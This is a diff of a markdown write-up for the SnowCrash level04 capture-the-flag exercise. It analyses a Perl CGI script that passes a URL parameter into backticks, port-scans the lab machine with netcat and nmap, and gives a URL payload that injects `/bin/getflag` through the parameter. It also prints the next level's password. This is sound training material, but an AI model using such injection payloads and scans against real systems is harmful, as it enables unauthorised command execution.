@@ -3,6 +3,7 @@
 
 ***
 
+# Steps
 
 ```shell
 level04@SnowCrash:~$ ls -l
@@ -18,21 +19,112 @@ level04@SnowCrash:~$ find / -user flag04 -print 2>/dev/null
 /rofs/var/www/level04/level04.pl
 ```
 
-https://www.cyberciti.biz/faq/linux-port-scanning/
 
-```shell
-nc -z -v 192.168.178.56 1-10000 2>&1 | grep "succeeded"
-```
 
-`4646 4747 4242 80`
+
+
+
 
 http://192.168.178.56:4747/level04.pl?x="\`/bin/getflag\`"
 
 
 
+
+## Script analysis
+
+When running `ls` we can find a file called `level04.pl`. .pl is the file extension for [Perl scripts](https://github.com/hennneh/snow-crash/wiki/Commands-and-Tools#phpperllua-scripting).
+Opening the file shows the following code:
+
+```shell
+#!/usr/bin/perl
+# localhost:4747
+use CGI qw{param};
+print "Content-type: text/html\n\n";
+sub x {
+  $y = $_[0];
+  print `echo $y 2>&1`;
+}
+x(param("x"));
+```
+
+When executing it with `./level04.pl`, we can see the following in the terminal:
+
+```shell
+Content-type: text/html
+
+```
+
+If we summarize the information gained so far (Perl script, _flag04_ ownership of var/www folders, script with html and port mention), it seems reasonable to assume that we are dealing with a web-based vulnerability here.
+
+https://www.cyberciti.biz/faq/linux-port-scanning/
+
+As netcat prints the port scanning output to the `stderr` file descriptor, we need to [redirect](https://github.com/hennneh/snow-crash/wiki/Commands-and-Tools#filedescriptor-redirection) it to the `stdout` one so that `grep` can filter the desired information. [[xxx]](https://unix.stackexchange.com/questions/292844/how-to-filter-the-success-message-when-using-nc-port-scan)
+
+```shell
+level04@SnowCrash:~$ nc -z -v 192.168.178.44 1-10000 2>&1 | grep "succeeded"
+Connection to 192.168.178.44 80 port [tcp/http] succeeded!
+Connection to 192.168.178.44 4242 port [tcp/*] succeeded!
+Connection to 192.168.178.44 4646 port [tcp/*] succeeded!
+Connection to 192.168.178.44 4747 port [tcp/*] succeeded!
+```
+
+Port 4747, which is mentioned in the script, is indeed open.
+
+Useful links to understand the code:
+https://perldoc.perl.org/perlsub
+
+https://stackoverflow.com/questions/818255/what-does-21-mean
+
+![image](https://user-images.githubusercontent.com/64751701/206800574-e47b6082-c7d4-4d9c-8a2b-28879c9a6367.png)
+
+
+Further links for ShellShock
+
+https://book.hacktricks.xyz/network-services-pentesting/pentesting-web/cgi
+
+backticks explained and how they run external programs from perl
+
+https://perlmaven.com/qx#:~:text=In%20Perl%20you%20can%20use,external%20programs%20without%20capturing%20output.
+
+sub keyword in perl explained
+
+https://perldoc.perl.org/functions/sub
+
+passing paramters with perl CGI
+
+https://www.cs.ait.ac.th/~on/O/oreilly/perl/learn32/ch18_04.htm
+
+redirecting file descriptor outputs
+
+
+With `ne2searoevaevoem4ov4ar8ap` as the password we can move on to _level05_. 
+```shell
+su level05
+```
+
+***
+# Sources
+
+http://www.cs.ru.nl/E.Poll/sws2/2015/slides/sws2_3_injection.pdf
+
+http://www-hera-b.desy.de/subgroup/computing/IT/www/selfhtml/cgiperl/intro/cgihtml.htm
+
+https://www.cs.ait.ac.th/~on/O/oreilly/perl/learn32/ch18_04.htm
+
+https://de.wikipedia.org/wiki/URL-Encoding
+
+https://www.mnm-team.org/pub/Diplomarbeiten/haub95/HTML-Version/node48.html
+
+https://stackoverflow.com/questions/2298787/passing-cgi-parameters-to-a-form-via-an-url
+
+
 ***
 
-# Steps
+# Appendix
+
+## Portscanning with nmap
+
+https://www.cyberciti.biz/networking/nmap-command-examples-tutorials/
 
 nmap does not exist on this machine, but we can run it from the outside and scan all the ports
 
@@ -66,91 +158,19 @@ OS and Service detection performed. Please report any incorrect results at https
 Nmap done: 1 IP address (1 host up) scanned in 43.03 seconds
 ```
 
-## Script analysis
-
-When running `ls` we can finde a file callen `level04.pl`. .pl is the file extension for Perl scripts.
-Opening the file shows the following code:
-
+https://nmap.org/nsedoc/scripts/http-shellshock.html
 ```shell
-#!/usr/bin/perl
-# localhost:4747
-use CGI qw{param};
-print "Content-type: text/html\n\n";
-sub x {
-  $y = $_[0];
-  print `echo $y 2>&1`;
-}
-x(param("x"));
-```
-
-When executing it with `./level04.pl`, we can see the following in the terminal:
-
-```shell
-Content-type: text/html
-
-```
-
-Useful links to understand the code:
-https://perldoc.perl.org/perlsub
-
-https://stackoverflow.com/questions/818255/what-does-21-mean
-
-![image](https://user-images.githubusercontent.com/64751701/206800574-e47b6082-c7d4-4d9c-8a2b-28879c9a6367.png)
-
-
-Further links for ShellShock
-
-https://book.hacktricks.xyz/network-services-pentesting/pentesting-web/cgi
-
-backticks explained and how they run external programs from perl
-
-https://perlmaven.com/qx#:~:text=In%20Perl%20you%20can%20use,external%20programs%20without%20capturing%20output.
-
-sub keyword in perl explained
-
-https://perldoc.perl.org/functions/sub
-
-passing paramters with perl CGI
-
-https://www.cs.ait.ac.th/~on/O/oreilly/perl/learn32/ch18_04.htm
-
-redirecting file descriptor outputs
-
-https://stackoverflow.com/questions/818255/what-does-21-mean
-
-```shell
-sudo nmap 192.168.178.44 -p 4747 --script=http-shellshock --script-args uri=/cgi-bin/admin.cgi
-Starting Nmap 7.80 ( https://nmap.org ) at 2022-11-30 19:10 CET
+~$ nmap 192.168.178.44 -p- --script=http-shellshock         
+Starting Nmap 7.80 ( https://nmap.org ) at 2022-12-10 09:40 CET
 Nmap scan report for 192.168.178.44
-Host is up (0.0011s latency).
-
+Host is up (0.013s latency).
+Not shown: 65531 closed ports
 PORT     STATE SERVICE
+80/tcp   open  http
+4242/tcp open  vrml-multi-use
+4646/tcp open  unknown
 4747/tcp open  buschtrommel
 
-Nmap done: 1 IP address (1 host up) scanned in 14.40 seconds
+Nmap done: 1 IP address (1 host up) scanned in 23.86 seconds
 ```
 
-With `ne2searoevaevoem4ov4ar8ap` as the password we can move on to _level05_. 
-```shell
-su level05
-```
-
-***
-# Sources
-
-http://www.cs.ru.nl/E.Poll/sws2/2015/slides/sws2_3_injection.pdf
-
-http://www-hera-b.desy.de/subgroup/computing/IT/www/selfhtml/cgiperl/intro/cgihtml.htm
-
-https://www.cs.ait.ac.th/~on/O/oreilly/perl/learn32/ch18_04.htm
-
-https://de.wikipedia.org/wiki/URL-Encoding
-
-https://www.mnm-team.org/pub/Diplomarbeiten/haub95/HTML-Version/node48.html
-
-https://stackoverflow.com/questions/2298787/passing-cgi-parameters-to-a-form-via-an-url
-
-
-***
-
-# Appendix
